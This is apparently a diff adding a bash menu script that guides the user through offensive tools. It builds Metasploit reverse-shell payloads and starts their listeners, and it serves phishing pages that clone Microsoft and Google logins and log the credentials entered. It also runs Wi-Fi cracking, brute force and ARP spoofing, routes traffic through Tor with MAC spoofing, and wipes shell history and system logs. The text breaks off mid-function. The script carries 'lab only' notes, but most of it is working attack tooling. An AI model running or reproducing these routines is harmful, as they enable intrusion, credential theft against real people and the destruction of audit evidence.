@@ -1,0 +1,667 @@
+#!/bin/bash
+# ============================================================
+#  LAB-MENU — the guided attack suite
+#  A wizard that walks you through the whole toolkit:
+#  asks for your details, sets up listeners/servers/ports,
+#  and launches the tool. Own-lab targets ONLY.
+#  Usage:  lab menu   (or run directly:  ~/bin/lab-menu)
+# ============================================================
+G='\033[1;32m'; R='\033[1;31m'; Y='\033[1;33m'; B='\033[1;34m'; N='\033[0m'
+BANNER="=========================================================="
+set +H   # no history expansion — keeps ! in wordlists safe
+
+# --- persistent defaults (set once via CONFIG -> set defaults) ---
+CONF=~/.lab_config
+conf_load() { [ -f "$CONF" ] && . "$CONF"; }
+conf_save() {
+  cat > "$CONF" << EOF
+LHOST="${LHOST:-127.0.0.1}"
+LPORT="${LPORT:-4444}"
+IFACE="${IFACE:-wlan1}"
+WORDLIST="${WORDLIST:-/usr/share/wordlists/rockyou.txt}"
+SRVPORT="${SRVPORT:-8080}"
+EOF
+  good "defaults saved to ~/.lab_config"
+}
+conf_load
+
+title() { echo -e "\n${G}$BANNER$N\n${G}  $1$N\n${G}$BANNER$N"; }
+ask()   { read -p "$(echo -e ${Y}"  ? $1: "${N})" ; }
+info()  { echo -e "${B}[i]${N} $1"; }
+good()  { echo -e "${G}[+]${N} $1"; }
+warn()  { echo -e "${R}[!]${N} $1"; }
+
+mk_pane() { # $1 = pane name, $2 = command
+  export DISPLAY=:0 XAUTHORITY=$HOME/.Xauthority 2>/dev/null
+  tmux send-keys -t "$1" C-c 2>/dev/null; sleep 1
+  tmux send-keys -t "$1" "clear" Enter; sleep 1
+  tmux send-keys -t "$1" "$2" Enter
+  info "launched in tmux pane [$1]"
+}
+
+menu_loop() {
+  # open the lab first — but only if it isn't already up (running from
+  # inside a lab window must not restart the very window you're in)
+  export DISPLAY=:0 XAUTHORITY=$HOME/.Xauthority 2>/dev/null
+  tmux has-session -t root 2>/dev/null || bash ~/xterm_launch.sh >/dev/null 2>&1
+  sleep 2
+  while true; do
+    CHOICE=$(dialog --stdout --begin 19 1 --title "LAB MENU" --menu "click an option — mouse works" 8 62 21 \
+      "1"  "Metasploit — reverse-shell listener" \
+      "2"  "Metasploit — port scan a target" \
+      "3"  "Wifite — automated Wi-Fi attack" \
+      "4"  "Phishing — credential harvester" \
+      "5"  "Aircrack — handshake capture + crack" \
+      "6"  "Hydra — brute-force a login" \
+      "7"  "SQLMap — test a URL for injection" \
+      "8"  "Gobuster — hunt web directories" \
+      "9"  "Netcat — open a listener" \
+      "10" "CLEAN TRACES — wipe history + logs" \
+      "11" "PROXIES — tor + proxychains + mac shuffle" \
+      "12" "CONFIG — lab settings + set defaults" \
+      "13" "NMAP — guided port scan" \
+      "14" "TSHARK — packet capture" \
+      "15" "JOHN/HASHCAT — crack a hash" \
+      "16" "NIKTO — web server scan" \
+      "17" "PHISHING TEMPLATES — library + customise" \
+      "18" "PAYLOAD BUILDER — msfvenom guided" \
+      "19" "TOOL INSTALLER — search + install" \
+      "20" "WORDLIST BUILDER — targeted lists" \
+      "21" "TUNNELS — ssh port forwards" \
+      "22" "BETERCAP — arp spoof + sniff" \
+      "23" "HACK A DEVICE — payload + listener" \
+      "24" "CLONE A SITE — template from any URL" \
+      "Q"  "Quit" 3>&1 1>&2 2>&3)
+    [ -z "$CHOICE" ] && CHOICE=Q
+    case $CHOICE in
+      1) msf_listener ;;
+      2) msf_portscan ;;
+      3) wifite_run ;;
+      4) phishing_run ;;
+      5) aircrack_run ;;
+      6) hydra_run ;;
+      7) sqlmap_run ;;
+      8) gobuster_run ;;
+      9) nc_listener ;;
+      10) clean_traces ;;
+      11) proxies_run ;;
+      12) config_run ;;
+      13) nmap_run ;;
+      14) tshark_run ;;
+      15) crack_run ;;
+      16) nikto_run ;;
+      17) phish_templates ;;
+      18) payload_builder ;;
+      19) tool_installer ;;
+      20) wordlist_builder ;;
+      21) tunnels_run ;;
+      22) bettercap_run ;;
+      23) hack_device ;;
+      24) clone_site ;;
+      0) ~/bin/lab status; echo; ~/bin/lab clean; read -p "  press enter";;
+      q|Q) dialog --stdout --begin 20 10 --title "LAB MENU" --msgbox "bye. stay smarter than the lock." 6 40; exit 0;;
+      *) warn "not a choice"; sleep 1;;
+    esac
+  done
+}
+
+# --- 1) metasploit reverse-shell listener --------------------
+msf_listener() {
+  title "METASPLOIT — REVERSE SHELL LISTENER"
+  ask "your IP (LHOST — default ${LHOST:-127.0.0.1})" ; LHOST="${REPLY:-${LHOST:-127.0.0.1}}"
+  ask "listen port (LPORT — default ${LPORT:-4444})"   ; LPORT="${REPLY:-${LPORT:-4444}}"
+  ask "payload [linux/windows/mac — default linux]"; P="${REPLY:-linux}"
+  case $P in
+    linux)   PAY="linux/x64/meterpreter/reverse_tcp"; EXT="elf" ;;
+    windows) PAY="windows/x64/meterpreter/reverse_tcp"; EXT="exe" ;;
+    mac)     PAY="osx/x64/meterpreter/reverse_tcp"; EXT="macho" ;;
+    *)       PAY="linux/x64/meterpreter/reverse_tcp"; EXT="elf" ;;
+  esac
+  cat > /tmp/handler.rc << EOF
+use exploit/multi/handler
+set PAYLOAD $PAY
+set LHOST $LHOST
+set LPORT $LPORT
+set ExitOnSession false
+exploit -j
+EOF
+  info "payload choice: $PAY"
+  ask "build the payload file now? [y/N]" ; B="$(echo ${REPLY:-n} | tr A-Z a-z)"
+  if [ "$B" = "y" ]; then
+    ask "payload filename [payload]" ; PF="${REPLY:-payload}.$EXT"
+    msfvenom -p "$PAY" LHOST=$LHOST LPORT=$LPORT -f $EXT -o ~/$PF
+    good "payload written to ~/$PF — copy it to the target"
+  fi
+  mk_pane root "msfconsole -q -r /tmp/handler.rc"
+  good "listener up on $LHOST:$LPORT in pane [root] — run the payload on the target"
+  read -p "  press enter"
+}
+
+# --- 2) metasploit port scan ----------------------------------
+msf_portscan() {
+  title "METASPLOIT — PORT SCAN"
+  ask "target IP (RHOSTS)" ; RHOST="${REPLY}"
+  ask "ports [1-1000]"     ; PORTS="${REPLY:-1-1000}"
+  mk_pane root "msfconsole -q -x 'use auxiliary/scanner/portscan/tcp; set RHOSTS $RHOST; set PORTS $PORTS; run'"
+  good "scan running in pane [root]"
+  read -p "  press enter"
+}
+
+# --- 3) wifite ------------------------------------------------
+wifite_run() {
+  title "WIFITE — AUTOMATED WI-FI ATTACK"
+  which wifite >/dev/null 2>&1 || { warn "wifite missing — installing"; sudo apt install -y wifite 2>&1 | tail -2; }
+  ask "interface [${IFACE:-wlan1}]" ; IFACE="${REPLY:-${IFACE:-wlan1}}"
+  mk_pane root "sudo wifite --interface $IFACE"
+  good "wifite running in pane [root] — own lab only"
+  read -p "  press enter"
+}
+
+# --- 4) phishing — local credential harvester -----------------
+phishing_run() {
+  title "PHISHING — LOCAL CREDENTIAL HARVESTER (lab only)"
+  ask "port to serve on [${SRVPORT:-8080}]" ; PORT="${REPLY:-${SRVPORT:-8080}}"
+  ask "what should the page pretend to be? [shed-wifi]" ; NAME="${REPLY:-shed-wifi}"
+  mkdir -p ~/phishlab
+  cat > ~/phishlab/index.html << EOF
+<!DOCTYPE html><html><head><title>$NAME — sign in</title></head>
+<body style="font-family:sans-serif;background:#111;color:#22c55e;text-align:center;padding-top:12vh">
+<h2>$NAME</h2><p style="color:#999">sign in to continue</p>
+<form method="POST" action="/">
+<input name="user" placeholder="username" style="padding:8px;margin:4px"><br>
+<input name="pass" type="password" placeholder="password" style="padding:8px;margin:4px"><br>
+<button type="submit">sign in</button></form>
+<p style="color:#555;font-size:12px">$NAME lab — do not enter real credentials</p></body></html>
+EOF
+  cat > ~/phishlab/server.py << 'EOF'
+import http.server, sys, datetime, os
+class H(http.server.BaseHTTPRequestHandler):
+    def log_message(self, *a): pass
+    def do_GET(self):
+        self.send_response(200); self.send_header("Content-Type","text/html"); self.end_headers()
+        self.wfile.write(open(os.path.join(os.path.dirname(os.path.abspath(__file__)),"index.html"),"rb").read())
+    def do_POST(self):
+        ln = int(self.headers.get("Content-Length",0)); data = self.rfile.read(ln).decode()
+        with open("/home/user/phishlab/creds.log","a") as f:
+            f.write(f"[{datetime.datetime.now()}] {data}\n")
+        self.send_response(302); self.send_header("Location","/"); self.end_headers()
+http.server.HTTPServer(("0.0.0.0", int(sys.argv[1])), H).serve_forever()
+EOF
+  pkill -f "server.py $PORT" 2>/dev/null
+  nohup python3 ~/phishlab/server.py $PORT >/dev/null 2>&1 &
+  good "phishing server up on http://127.0.0.1:$PORT"
+  info "creds land in ~/phishlab/creds.log — tail -f ~/phishlab/creds.log"
+  mk_pane root "tail -f ~/phishlab/creds.log"
+  read -p "  press enter"
+}
+
+# --- 5) aircrack suite -----------------------------------------
+aircrack_run() {
+  title "AIRCRACK — HANDSHAKE CAPTURE + CRACK"
+  ask "interface [${IFACE:-wlan1}]" ; IFACE="${REPLY:-${IFACE:-wlan1}}"
+  ask "target BSSID (from your scan)" ; BSSID="${REPLY}"
+  ask "target channel" ; CH="${REPLY}"
+  mk_pane root "sudo ip link set $IFACE down; sudo iw $IFACE set type monitor; sudo ip link set $IFACE up; sleep 1; sudo airodump-ng $IFACE -c $CH --bssid $BSSID -w ~/captures/shedlab"
+  good "capture running in pane [root]"
+  info "then kick: sudo aireplay-ng -0 5 -a $BSSID $IFACE"
+  info "then crack: sudo aircrack-ng -w ~/rockyou.txt ~/captures/shedlab-01.cap"
+  read -p "  press enter"
+}
+
+# --- 6) hydra --------------------------------------------------
+hydra_run() {
+  title "HYDRA — BRUTE FORCE"
+  ask "target IP" ; TGT="${REPLY}"
+  ask "service [ssh/http-get/ftp]" ; SVC="${REPLY:-ssh}"
+  ask "username (-l)" ; USER="${REPLY}"
+  ask "wordlist [${WORDLIST:-/usr/share/wordlists/rockyou.txt}]" ; WL="${REPLY:-$WORDLIST}"
+  mk_pane root "hydra -l $USER -P $WL $TGT $SVC -t 4"
+  good "hydra running in pane [root]"
+  read -p "  press enter"
+}
+
+# --- 7) sqlmap -------------------------------------------------
+sqlmap_run() {
+  title "SQLMAP — INJECTION TEST (own target only)"
+  ask "URL with parameter" ; URL="${REPLY}"
+  ask "risk/level [0 normal, 1 risky]" ; RL="${REPLY:-0}"
+  if [ "$RL" = "1" ]; then EXTRA="--risk=3 --level=5"; else EXTRA=""; fi
+  mk_pane root "sqlmap -u \"$URL\" --batch $EXTRA"
+  good "sqlmap running in pane [root]"
+  read -p "  press enter"
+}
+
+# --- 8) gobuster -----------------------------------------------
+gobuster_run() {
+  title "GOBUSTER — DIRECTORY HUNT"
+  ask "target URL" ; URL="${REPLY}"
+  ask "wordlist [default dirb common]" ; WL="${REPLY:-/usr/share/wordlists/dirb/common.txt}"
+  mk_pane root "gobuster dir -u $URL -w $WL -t 20"
+  good "gobuster running in pane [root]"
+  read -p "  press enter"
+}
+
+# --- 9) netcat listener ----------------------------------------
+nc_listener() {
+  title "NETCAT — LISTENER"
+  ask "port [${LPORT:-4444}]" ; PORT="${REPLY:-${LPORT:-4444}}"
+  mk_pane root "nc -lvnp $PORT"
+  good "listening on $PORT in pane [root] — connect with: echo hi | nc 127.0.0.1 $PORT"
+  read -p "  press enter"
+}
+
+# --- 10) clean traces ------------------------------------------
+clean_traces() {
+  title "CLEAN TRACES — WIPE HISTORY + LOGS"
+  warn "this wipes shell history, tmux scrollback, recent files + common logs on THIS box"
+  ask "confirm [y/N]" ; C="$(echo ${REPLY:-n} | tr A-Z a-z)"
+  [ "$C" != "y" ] && { info "cancelled"; return; }
+  # shell histories
+  history -c 2>/dev/null
+  : > ~/.bash_history 2>/dev/null
+  : > ~/.zsh_history 2>/dev/null
+  rm -f ~/.zsh_history.* ~/.bash_history.* 2>/dev/null
+  rm -f ~/.python_history ~/.lesshst ~/.viminfo ~/.wget-hsts 2>/dev/null
+  # tmux scrollback
+  for s in root earwig lab; do tmux clear-history -t $s 2>/dev/null; done
+  # recently-used + trash
+  rm -f ~/.local/share/recently-used.xbel ~/.local/share/recently-used.xbel.* 2>/dev/null
+  # common logs (this box)
+  sudo sh -c 'rm -f /var/log/auth.log* /var/log/syslog* /var/log/kern.log* /var/log/dpkg.log* 2>/dev/null'
+  sudo journalctl --vacuum-time=1h >/dev/null 2>&1
+  # lab artifacts: phish creds + stray hash/scan files
+  rm -f ~/phishlab/creds.log ~/hash.txt ~/hashcat.txt ~/scan.txt 2>/dev/null
+  tmux send-keys -t root C-c 2>/dev/null; tmux send-keys -t root "clear" Enter
+  tmux send-keys -t earwig C-c 2>/dev/null; tmux send-keys -t earwig "clear" Enter
+  good "traces cleaned: history, scrollback, recent files, auth/sys logs, lab artifacts"
+  info "note: journalctl --vacuum keeps the last hour of journal"
+  read -p "  press enter"
+}
+
+# --- 11) proxies + obfuscation ----------------------------------
+proxies_run() {
+  title "PROXIES — TOR + PROXYCHAINS + MAC SHUFFLE"
+  which tor >/dev/null 2>&1 || { warn "tor missing — installing"; sudo apt install -y tor 2>&1 | tail -1; }
+  which proxychains4 >/dev/null 2>&1 || { warn "proxychains4 missing — installing"; sudo apt install -y proxychains4 2>&1 | tail -1; }
+  which macchanger >/dev/null 2>&1 || { warn "macchanger missing — installing"; sudo apt install -y macchanger 2>&1 | tail -1; }
+  # make sure proxychains routes through tor
+  sudo sed -i "s/^strict_chain/#strict_chain/; s/^#dynamic_chain/dynamic_chain/" /etc/proxychains4.conf 2>/dev/null
+  grep -q "socks5 127.0.0.1 9050" /etc/proxychains4.conf || echo "socks5 127.0.0.1 9050" | sudo tee -a /etc/proxychains4.conf >/dev/null
+  sudo systemctl start tor 2>/dev/null; sleep 3
+  good "tor: $(sudo systemctl is-active tor 2>/dev/null)"
+  info "exit IP through tor: $(timeout 20 proxychains4 -q curl -s ifconfig.me 2>/dev/null || echo 'checking...')"
+  ask "shuffle the Alfa MAC (wlan1) now? [y/N]" ; M="$(echo ${REPLY:-n} | tr A-Z a-z)"
+  if [ "$M" = "y" ]; then
+    sudo ip link set wlan1 down 2>/dev/null
+    sudo macchanger -r wlan1 2>&1 | grep -E "Current|New" 
+    sudo ip link set wlan1 up 2>/dev/null
+    good "wlan1 MAC shuffled"
+  fi
+  info "use: proxychains4 nmap -sT 1.2.3.4   (routed through tor)"
+  info "use: proxychains4 curl ifconfig.me   (check the exit IP)"
+  info "use: sudo macchanger -r wlan1        (randomize any interface)"
+  read -p "  press enter"
+}
+
+# --- 12) config + reset ------------------------------------------
+config_run() {
+  while true; do
+    CC=$(dialog --stdout --begin 19 1 --title "CONFIG" --menu "defaults: LHOST=${LHOST:-127.0.0.1} · LPORT=${LPORT:-4444} · IFACE=${IFACE:-wlan1} · port=${SRVPORT:-8080}" 8 62 8 \
+      "0" "SET DEFAULTS ONCE (reused everywhere)" \
+      "1" "show current lab config" \
+      "2" "change default interface" \
+      "3" "change default wordlist" \
+      "4" "lab reset (networking)" \
+      "5" "check OBS rig (optional, needs obs_check on PATH)" \
+      "Q" "back to menu" 3>&1 1>&2 2>&3)
+    [ -z "$CC" ] && CC=Q
+    case $CC in
+      0) ask "your IP (LHOST) [${LHOST:-127.0.0.1}]" ; LHOST="${REPLY:-${LHOST:-127.0.0.1}}"
+         ask "default port (LPORT) [${LPORT:-4444}]" ; LPORT="${REPLY:-${LPORT:-4444}}"
+         ask "attack interface [${IFACE:-wlan1}]" ; IFACE="${REPLY:-${IFACE:-wlan1}}"
+         ask "web server port [${SRVPORT:-8080}]" ; SRVPORT="${REPLY:-${SRVPORT:-8080}}"
+         ask "wordlist [${WORDLIST:-/usr/share/wordlists/rockyou.txt}]" ; WORDLIST="${REPLY:-${WORDLIST:-/usr/share/wordlists/rockyou.txt}}"
+         conf_save ;;
+      1) ~/bin/lab status; read -p "  press enter";;
+      2) ask "default interface [${IFACE:-wlan1}]" ; IFACE="${REPLY:-$IFACE}"; conf_save;;
+      3) ask "default wordlist [${WORDLIST:-/usr/share/wordlists/rockyou.txt}]" ; WORDLIST="${REPLY:-$WORDLIST}"; conf_save;;
+      4) ~/bin/lab reset; read -p "  press enter";;
+      5) if command -v obs_check >/dev/null 2>&1; then obs_check "${OBS_HOST:-127.0.0.1}"; else warn "obs_check not on PATH — skip"; fi; read -p "  press enter";;
+      q|Q) return;;
+      *) warn "not a choice";;
+    esac
+  done
+}
+
+# --- 13) nmap ------------------------------------------------
+nmap_run() {
+  title "NMAP — GUIDED PORT SCAN"
+  ask "target IP/host" ; TGT="${REPLY}"
+  ask "scan type [1 basic, 2 version -sV, 3 syn -sS, 4 all -A]" ; T="${REPLY:-1}"
+  case $T in
+    2) mk_pane root "nmap -sV $TGT" ;;
+    3) mk_pane root "sudo nmap -sS $TGT" ;;
+    4) mk_pane root "nmap -A $TGT" ;;
+    *) mk_pane root "nmap $TGT" ;;
+  esac
+  good "nmap running in pane [root]"
+  read -p "  press enter"
+}
+
+# --- 14) tshark ----------------------------------------------
+tshark_run() {
+  title "TSHARK — PACKET CAPTURE"
+  ask "interface [any/lo/wlan0/wlan1]" ; IF="${REPLY:-any}"
+  ask "capture n packets [50]" ; N="${REPLY:-50}"
+  ask "save to file? [path, or leave blank]" ; OUT="${REPLY}"
+  if [ -n "$OUT" ]; then
+    mk_pane root "sudo tshark -i $IF -c $N -w $OUT"
+    info "capture writing to $OUT — read later with: tshark -r $OUT"
+  else
+    mk_pane root "sudo tshark -i $IF -c $N"
+  fi
+  good "tshark running in pane [root]"
+  read -p "  press enter"
+}
+
+# --- 15) john / hashcat ----------------------------------------
+crack_run() {
+  title "JOHN / HASHCAT — CRACK A HASH"
+  ask "hash file path [~/hash.txt]" ; HF="${REPLY:-$HOME/hash.txt}"
+  ask "wordlist [${WORDLIST:-/usr/share/wordlists/rockyou.txt}]" ; WL="${REPLY:-$WORDLIST}"
+  ask "tool [john/hashcat]" ; TOOL="${REPLY:-john}"
+  if [ "$TOOL" = "hashcat" ]; then
+    ask "hashcat mode [0=md5, 1000=ntlm, 22000=wpa]" ; M="${REPLY:-0}"
+    rm -f ~/.local/share/hashcat/hashcat.potfile 2>/dev/null
+    mk_pane root "hashcat -m $M -a 0 $HF $WL"
+    good "hashcat running in pane [root]"
+  else
+    mk_pane root "john --wordlist=$WL $HF"
+    good "john running in pane [root] — check with: john --show $HF"
+  fi
+  read -p "  press enter"
+}
+
+# --- 16) nikto ------------------------------------------------
+nikto_run() {
+  title "NIKTO — WEB SERVER SCAN (own target)"
+  ask "target URL" ; URL="${REPLY}"
+  mk_pane root "nikto -h $URL"
+  good "nikto running in pane [root] — the findings roll in at the end"
+  read -p "  press enter"
+}
+
+# --- phishing server bootstrap (shared) ------------------------
+ensure_harvester() {
+  mkdir -p ~/phishlab
+  if [ ! -f ~/phishlab/server.py ]; then
+    cat > ~/phishlab/server.py << 'EOF'
+import http.server, sys, datetime, os
+class H(http.server.BaseHTTPRequestHandler):
+    def log_message(self, *a): pass
+    def do_GET(self):
+        self.send_response(200); self.send_header("Content-Type","text/html"); self.end_headers()
+        self.wfile.write(open(os.path.join(os.path.dirname(os.path.abspath(__file__)),"index.html"),"rb").read())
+    def do_POST(self):
+        ln = int(self.headers.get("Content-Length",0)); data = self.rfile.read(ln).decode()
+        with open("/home/user/phishlab/creds.log","a") as f:
+            f.write(f"[{datetime.datetime.now()}] {data}\n")
+        self.send_response(302); self.send_header("Location","/"); self.end_headers()
+http.server.HTTPServer(("0.0.0.0", int(sys.argv[1])), H).serve_forever()
+EOF
+    good "harvester server created (~/phishlab/server.py)"
+  fi
+}
+
+# --- 17) phishing template library ----------------------------
+phish_templates() {
+  title "PHISHING TEMPLATES — LIBRARY"
+  ensure_harvester
+  mkdir -p ~/phishlab/templates
+  # template set: microsoft, google, wifi portal, generic
+  cat > ~/phishlab/templates/microsoft.html << 'EOF'
+<!DOCTYPE html><html><head><title>Sign in to your account</title></head>
+<body style="font-family:'Segoe UI',sans-serif;background:#f2f2f2;text-align:center;padding-top:10vh">
+<div style="background:#fff;max-width:340px;margin:auto;padding:30px;box-shadow:0 2px 8px rgba(0,0,0,.2)">
+<img src="https://img-prod-cms-rt-microsoft-com.akamaized.net/cms/api/am/imageFileData/RE1Mu3b?ver=5c31" style="height:40px" alt="logo">
+<h2 style="font-size:20px;font-weight:600">Sign in</h2>
+<input placeholder="Email, phone, or Skype" style="width:100%;padding:10px;margin:8px 0;border:1px solid #666"><br>
+<input type="password" placeholder="Password" style="width:100%;padding:10px;margin:8px 0;border:1px solid #666"><br>
+<button style="background:#0067b8;color:#fff;border:0;padding:10px 24px;margin-top:12px;cursor:pointer">Next</button>
+<p style="font-size:11px;color:#999">LAB COPY — never enter real credentials</p></div></body></html>
+EOF
+  cat > ~/phishlab/templates/google.html << 'EOF'
+<!DOCTYPE html><html><head><title>Sign in — Google Accounts</title></head>
+<body style="font-family:'Google Sans',sans-serif;background:#fff;text-align:center;padding-top:8vh">
+<div style="max-width:400px;margin:auto;border:1px solid #dadce0;border-radius:8px;padding:40px 30px">
+<img src="https://www.gstatic.com/images/branding/googlelogo/2x/googlelogo_color_92x30dp.png" style="height:30px" alt="Google">
+<h2 style="font-weight:400">Sign in</h2>
+<p style="color:#5f6368">to continue to the lab</p>
+<input placeholder="Email or phone" style="width:100%;padding:12px;margin:12px 0;border:1px solid #dadce0;border-radius:4px"><br>
+<input type="password" placeholder="Enter your password" style="width:100%;padding:12px;margin:12px 0;border:1px solid #dadce0;border-radius:4px"><br>
+<button style="background:#1a73e8;color:#fff;border:0;padding:10px 26px;border-radius:4px;cursor:pointer">Next</button>
+<p style="font-size:11px;color:#999">LAB COPY — never enter real credentials</p></div></body></html>
+EOF
+  cat > ~/phishlab/templates/wifi-portal.html << 'EOF'
+<!DOCTYPE html><html><head><title>Connect to Wi-Fi</title></head>
+<body style="font-family:sans-serif;background:#111;color:#eee;text-align:center;padding-top:10vh">
+<div style="background:#1c1c1c;max-width:360px;margin:auto;padding:30px;border-radius:10px;border:1px solid #333">
+<h2 style="color:#22c55e">__NAME__</h2>
+<p style="color:#999">enter the network password to connect</p>
+<input type="password" placeholder="Wi-Fi password" style="width:100%;padding:12px;margin:12px 0;background:#000;color:#22c55e;border:1px solid #333;border-radius:6px"><br>
+<button style="background:#22c55e;color:#000;border:0;padding:12px 30px;border-radius:6px;cursor:pointer;font-weight:700">Connect</button>
+<p style="font-size:11px;color:#666">__NAME__ lab — never enter real passwords</p></div></body></html>
+EOF
+  TP=$(dialog --stdout --begin 19 1 --title "PHISHING TEMPLATES" --menu "pick a template" 7 50 5 \
+    "1" "Microsoft 365" \
+    "2" "Google sign-in" \
+    "3" "Wi-Fi captive portal" \
+    "4" "custom (blank canvas)" 3>&1 1>&2 2>&3)
+  case $TP in
+    1) SRC=microsoft.html ;;
+    2) SRC=google.html ;;
+    3) SRC=wifi-portal.html ;;
+    *) SRC=wifi-portal.html ;;
+  esac
+  ask "page title / network name" ; NAME="${REPLY:-lab}"
+  ask "port to serve on [${SRVPORT:-8080}]" ; PORT="${REPLY:-${SRVPORT:-8080}}"
+  if [ "$SRC" = "wifi-portal.html" ]; then
+    sed "s|__NAME__|$NAME|g" ~/phishlab/templates/$SRC > ~/phishlab/index.html
+  else
+    cp ~/phishlab/templates/$SRC ~/phishlab/index.html
+  fi
+  pkill -f "server.py $PORT" 2>/dev/null
+  nohup python3 ~/phishlab/server.py $PORT >/dev/null 2>&1 &
+  good "template [$SRC] live on http://127.0.0.1:$PORT"
+  info "creds land in ~/phishlab/creds.log — tail -f ~/phishlab/creds.log"
+  mk_pane root "tail -f ~/phishlab/creds.log"
+  read -p "  press enter"
+}
+
+# --- 18) payload builder ----------------------------------------
+payload_builder() {
+  title "PAYLOAD BUILDER — MSFVENOM"
+  ask "target OS [linux/windows/android/mac]" ; OS="${REPLY:-linux}"
+  ask "your IP (LHOST) [${LHOST:-127.0.0.1}]" ; LH="${REPLY:-$LHOST}"
+  ask "port (LPORT) [${LPORT:-4444}]" ; LP="${REPLY:-${LPORT:-4444}}"
+  ask "output filename [payload]" ; PF="${REPLY:-payload}"
+  case $OS in
+    windows) PAY="windows/x64/meterpreter/reverse_tcp"; EXT="exe" ;;
+    android) PAY="android/meterpreter/reverse_tcp"; EXT="apk" ;;
+    mac)     PAY="osx/x64/meterpreter/reverse_tcp"; EXT="macho" ;;
+    *)       PAY="linux/x64/meterpreter/reverse_tcp"; EXT="elf" ;;
+  esac
+  info "payload: $PAY"
+  mk_pane root "msfvenom -p $PAY LHOST=$LH LPORT=$LP -f $EXT -o ~/$PF.$EXT"
+  good "building ~/$PF.$EXT in pane [root]"
+  info "then: option 1 in this menu starts the matching listener"
+  read -p "  press enter"
+}
+
+# --- 19) tool installer -----------------------------------------
+tool_installer() {
+  title "TOOL INSTALLER — SEARCH + INSTALL"
+  ask "tool name to search (apt)" ; Q="${REPLY}"
+  info "searching:"
+  apt search "$Q" 2>/dev/null | grep -E "^[a-z0-9]" | head -10
+  ask "install which package (exact name)?" ; PKG="${REPLY}"
+  if [ -n "$PKG" ]; then
+    sudo apt install -y "$PKG" 2>&1 | tail -3
+    good "installed: $PKG"
+  fi
+  read -p "  press enter"
+}
+
+# --- 20) wordlist builder ----------------------------------------
+wordlist_builder() {
+  title "WORDLIST BUILDER — TARGETED LISTS"
+  ask "base words (comma separated, e.g. shed,kitten,lab,2026)" ; BASE="${REPLY}"
+  ask "output file [~/custom.txt]" ; OUT="${REPLY:-$HOME/custom.txt}"
+  ask "add common mutations? [y/N]" ; MUT="$(echo ${REPLY:-n} | tr A-Z a-z)"
+  : > "$OUT"
+  IFS=',' read -ra WORDS <<< "$BASE"
+  for w in "${WORDS[@]}"; do
+    w=$(echo "$w" | tr -d ' ')
+    echo "$w" >> "$OUT"
+    [ "$MUT" = "y" ] && {
+      echo "$w"1 >> "$OUT"; echo "$w"2 >> "$OUT"; echo "$w"123 >> "$OUT"
+      echo "$w"'!' >> "$OUT"; echo "$w""$w" >> "$OUT"
+      echo "${w^}" >> "$OUT"; echo "${w^}1" >> "$OUT"; echo "${w^}"'!' >> "$OUT"
+      echo "$w"2024 >> "$OUT"; echo "$w"2025 >> "$OUT"; echo "$w"2026 >> "$OUT"
+    }
+  done
+  good "wordlist written: $(wc -l < "$OUT") lines → $OUT"
+  info "feed it to hydra: hydra -l user -P $OUT target ssh"
+  info "or john:  john --wordlist=$OUT hash.txt"
+  read -p "  press enter"
+}
+
+# --- 21) tunnels ------------------------------------------------
+tunnels_run() {
+  title "SSH TUNNELS — PORT FORWARDS"
+  TT=$(dialog --stdout --begin 19 1 --title "SSH TUNNELS" --menu "what kind of tunnel?" 7 50 4 \
+    "1" "local forward (reach a remote service)" \
+    "2" "remote forward (expose a local service)" \
+    "3" "socks proxy (dynamic)" 3>&1 1>&2 2>&3)
+  ask "ssh jump host (user@host)" ; JUMP="${REPLY}"
+  case $TT in
+    1) ask "remote service host" ; RH="${REPLY:-127.0.0.1}"
+       ask "remote port" ; RP="${REPLY}"
+       ask "local port" ; LP="${REPLY:-$RP}"
+       mk_pane root "ssh -N -L $LP:$RH:$RP $JUMP"
+       good "local:$LP -> $RH:$RP via $JUMP — browse http://127.0.0.1:$LP" ;;
+    2) ask "local port to expose" ; LP="${REPLY}"
+       ask "remote bind port" ; RP="${REPLY:-$LP}"
+       mk_pane root "ssh -N -R $RP:127.0.0.1:$LP $JUMP"
+       good "$JUMP:$RP -> your 127.0.0.1:$LP" ;;
+    3) ask "local socks port [1080]" ; SP="${REPLY:-1080}"
+       mk_pane root "ssh -N -D $SP $JUMP"
+       good "socks proxy on 127.0.0.1:$SP — point proxychains/browser at it" ;;
+  esac
+  read -p "  press enter"
+}
+
+# --- 22) bettercap ----------------------------------------------
+bettercap_run() {
+  title "BETERCAP — ARP SPOOF + SNIFF (own lab net)"
+  which bettercap >/dev/null 2>&1 || { warn "bettercap missing — installing"; sudo apt install -y bettercap 2>&1 | tail -1; }
+  ask "interface [wlan0]" ; IF="${REPLY:-wlan0}"
+  ask "target IP to spoof (the victim — lab device)" ; TGT="${REPLY}"
+  ask "gateway IP (the router)" ; GW="${REPLY}"
+  mk_pane root "sudo bettercap -iface $IF"
+  info "in the bettercap shell run:"
+  info "  net.probe on"
+  info "  set arp.spoof.targets $TGT"
+  info "  set arp.spoof.whitelist $GW"
+  info "  arp.spoof on"
+  info "  net.sniff on"
+  good "bettercap running in pane [root]"
+  read -p "  press enter"
+}
+
+# --- 23) hack a device — full guided flow ----------------------
+hack_device() {
+  title "HACK A DEVICE — GUIDED (PERMISSION ONLY)"
+  warn "only ever run this against a device you own / have written permission to test"
+  echo "  1)  Android phone"
+  echo "  2)  Windows PC"
+  echo "  3)  Linux box"
+  read -p "$(echo -e ${Y}"  what device: "${N})" DT
+  case $DT in
+    1) PAY="android/meterpreter/reverse_tcp"; EXT="apk"; LABEL="Android APK" ;;
+    2) PAY="windows/x64/meterpreter/reverse_tcp"; EXT="exe"; LABEL="Windows EXE" ;;
+    3) PAY="linux/x64/meterpreter/reverse_tcp"; EXT="elf"; LABEL="Linux ELF" ;;
+    *) PAY="linux/x64/meterpreter/reverse_tcp"; EXT="elf"; LABEL="Linux ELF" ;;
+  esac
+  ask "your IP (LHOST) [${LHOST:-127.0.0.1}]" ; LH="${REPLY:-$LHOST}"
+  ask "port [${LPORT:-4444}]" ; LP="${REPLY:-${LPORT:-4444}}"
+  ask "output filename [payload]" ; PF="${REPLY:-payload}"
+  info "payload: $PAY"
+  # build the payload
+  mk_pane root "msfvenom -p $PAY LHOST=$LH LPORT=$LP -f $EXT -o ~/$PF.$EXT"
+  good "payload building in pane [root] → ~/$PF.$EXT"
+  info "next: get ~/$PF.$EXT onto the target device (email/usb/sideload)"
+  read -p "  when the payload is on the target, press enter to start the listener"
+  # start the listener
+  cat > /tmp/handler.rc << EOF
+use exploit/multi/handler
+set PAYLOAD $PAY
+set LHOST $LH
+set LPORT $LP
+set ExitOnSession false
